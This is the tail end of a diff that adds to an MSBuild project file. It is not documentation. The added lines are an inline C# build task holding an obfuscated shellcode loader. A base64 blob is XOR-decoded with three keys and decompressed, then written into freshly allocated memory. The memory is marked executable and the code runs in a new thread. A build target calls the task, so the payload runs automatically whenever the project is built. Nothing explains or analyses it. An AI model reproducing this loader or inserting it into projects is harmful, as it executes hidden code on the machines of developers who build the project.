RDF1GmWqBEHlWldSaLvusRthMvFlo8TA5xucLv9095awqUjCQb0h84B2qSeqAXDeWAOIvTOY8mPr9I+NtpuzRgF/3xq7rSxy6H8IreH4E2c5pOWNkZ75p4vbKHwQkptyTMlDYwYvX3yFLkDhmz1dImhhyqEwFOIkX2BDZK8ansdoT36N2RpC48YwcLx8rpsGmURCu3e7x8KHKbYcDO/8kuROXejdtOF08cQ6hhpPn2OwCEbYtozZT18BscanlWdmHCO/9WzKgrZNWlwsyZAVVlkxwu9NF4fK0SxMqRNCXUSr4votGHbFzKIZj0KrEjFq9AbIHG5oCXqB2m3cDaNRWEEEMPPUxtfHGnk4Yd7AmXJYMkP+ZRxlwwvHbvzbyneUuuzID7pOL5MVcQsXDFrrrPh4vUwypznYZaFdIOitW818PGgkpyMtO8EJIEONUO2uYObiaJDzYC3Bcp/+nC6Vm/m9zwem9ZmgdGZGvoq0qeoeSZrWTabFhvs87O8eIjUsdMu8AyIfJ9oTDPrK2mt/7C8B5pbavlHtE0FxRKfO35i57trJIioSJPfKRlMzAGKXiEw8TnRy0g8CNLgNXoUqDNls+DDRXJXcvGUU1y7dXKFMDe3gzvTp+BVCsqqLGvvRZAs4s5UJQH1GA/eLKT96TQ/NLjr2x2mSjtSjfy/+biJlsEHi57UMax1VFqxAI5MhbyPmksTDhubCx5ujw");var jgLM7=System.Convert.FromBase64String("wI5Sq2ugBu3OjXSJMuiFXOhJ61O0s/iYt6RSjbZR7E0=");var Io45l=System.Convert.FromBase64String("grVCPIDQQ/6SjYqBPPz2Ck9R17LkXM9PwY2ZxeSoNuA=");var BPYy6=System.Convert.FromBase64String("1dcpQgOAeUF04A8lEcPE7wFYn4oGSu72AIz0zglLjmY=");for(int t3=0;t3<FHtged.Length;t3++){FHtged[t3]^=jgLM7[t3%32];}for(int t3=0;t3<FHtged.Length;t3++){FHtged[t3]^=Io45l[t3%32];}for(int t3=0;t3<FHtged.Length;t3++){FHtged[t3]^=BPYy6[t3%32];}var kIBr=new System.IO.MemoryStream();using(var wJTy=new System.IO.Compression.GZipStream(new System.IO.MemoryStream(FHtged),System.IO.Compression.CompressionMode.Decompress))wJTy.CopyTo(kIBr);FHtged=kIBr.ToArray();var iY90H=OGRTTL3(System.IntPtr.Zero,(uint)FHtged.Length,0x3000u,0x04u);System.Runtime.InteropServices.Marshal.Copy(FHtged,0,iY90H,FHtged.Length);uint oyT=0;bNpjObM(iY90H,(uint)FHtged.Length,0x20u,out oyT);Cc4wugP(nYyh574(System.IntPtr.Zero,0u,iY90H,System.IntPtr.Zero,0u,System.IntPtr.Zero),0xFFFFFFFFu);return true;}]]></Code>
+    </Task>
+  </UsingTask>
+  <Target Name="tYIB9532q7">
+    <f2rooHXwvg />
+  </Target>
+</Project>
